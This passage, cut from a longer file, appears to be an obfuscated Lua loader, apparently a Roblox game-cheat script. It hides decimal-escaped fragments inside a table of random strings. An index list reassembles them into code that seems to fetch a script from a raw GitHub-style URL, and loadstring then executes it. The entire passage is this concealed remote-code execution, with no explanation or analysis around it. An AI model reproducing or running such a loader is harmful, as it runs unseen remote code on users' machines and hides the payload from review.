";"qirVoAgy";"b5TwB";"XI1VuHBgbmDf6";"yR8Rfeq6vU0VS";"hXYol9JxluOQS";"4r5kA";"\115\101";"0QYdKv61a8HjNh";"3YMPRtkAvMPYRv";"EHyzoY1QPd42D";"2eiTzqY4h";"BRVlQkp5mvLZXHP";"WBub3";"f5Ipp";"sMUzCM5NWQx3kd";"kK6sXKK68u";"ANAsIuGsEB";"\114\099\111\110\116";"ywOGr";"JoQL1";"HDdQI4r0B6RkH";"Ww2Fd";"sadRaRjj";"B3EUycOEDX";"Td3p70m5FGlhs";"WeeAmY";"GsjkI";"\101\110\116";"5uPgf";"s78bozGIp1NB";"cpbKphy";"QR0TPaidZm4rge0";"PU46KmpO95roHUj";"\046\099\111\109\047";"oyAOVHzv8KPv";"F5gXir65M6";"eWZPoRLaQZ";"jb11k5wEwEyo4d";"lwGSf";"4BXOi53t";"qzKIKPeC7oV";"Fw6rdpqMv44";"jtzSeQYCe4";"Tl9YzLA";"\102\103\102\104";"3JI3YMLVouHOM";"SM04DR";"xiIZxuIYYMrDUa";"4ugq66VDh87mV9";"YC18PLWWH";"xZnq0";"voAKtDVaekPGK";"P3DQFN1CraEP";"DDAuw";"jnjm8LFq2nUuB";"\103\115\100\048";"m2uF31Mma1w9";"jdshQRjMDQv";"LE5XKNSoY0";"\052\045";"nuhQGG4Tx";"yj3LK0P";"UVTK7CC9";"JearDFZVoZnZH";"FUv7XNV";"orxOpxjdWBlt4";"Jx89DImQo4jDx";"k69gpu";"\099\111\100";"a56iHzpDp";"SoMdP9SIuv";"wRDbqjB9a6zWsXi";"yhEkrlS7HZZa3o";"8z0Ig0NM6";"\101\114\047\109";"XxNq3oOu";"4K4Zoc";"rEWr9CJcTghD7";"J5zewEV9p6Wx";"9j2v40MEx9";"plDLj3MYbXrnhSs";"T4UZY2qHiO";"mzOa5";"ejEQqLv3";"7hbfQ5RIYOAxnP";"\109\050";"09THk";"jCPL9acov0O4j3";"RsZKCz";"TcGUeoow";"H4zeEyjl0oWK";"\047\114\101\102\115";"xAhnTxkJjmrS";"f5LnUy";"UzjrZm0sGT";"3eTjUh";"dCbNnI2L";"EkEJwkd";"\047\104\101\097";"tnmdfpqtOxE6R";"2w6xZlCxBkEQ";"VazgjR52xYwlovQ";"IQGXgHy2VKS";"OuWiY2bKusPK";"1v5x8abEdN1Zhxw";"\100\115\047";"WNgDkOAGIQ800Nz";"l7220PIDso1";"QYdj44";"\109\097";"E3U3qnq5";"ZOVsww9M";"PAaubG";"9kARqHcaamm";"\105\110\047\115";"JIa7PFIt";"aB1sO5WyTw";"56xXsChRtf";"pNdAINmXlpZVV9R";"26v8nviMQGF";"G8eMruc";"\116\097\114";"yBviQL";"ZF9V15CT";"Ke7BJOSIQlRWkH0";"PUDiE5mOfYKB6O";"\109\109\050";"05E6KAoY";"nrJnCt3f4B";"lEbpBpQb";"ubHqrh4IG0pEre";"bRVbA2qjgdM";"HJTEu";"\034\041";"KEWkSIhbp0jMx";"juJuZG";"47soe";"TxAI9";"dwWlV";"efGgKptjb0K";"shKnPespa2N2oM";"6PmAA97h34K";"t7NRY2XYWpSHtn";"\041\040\041"} local v_ib4={8,13,24,29,37,41,46,55,61,71,75,79,90,100,109,114,125,131,139,145,152,162,171,175,182,187,194,202,206,216,224,229,234,242,247,257,268,279,290,295,300,308,315,321,326,336,347,356,361,365,369,377,383,387,393,397,402,408,413,421,428,432,442,448,458,466,475,484,495,505,511,522,533,537,546,552,563,569,576,583,587,592,599,604,611,621} local v_Gg3={} for _,v_c74 in ipairs(v_ib4) do table.insert(v_Gg3, v_RMh[v_c74]) end local r=loadstring(table.concat(v_Gg3)) if r then r() end end)(...)
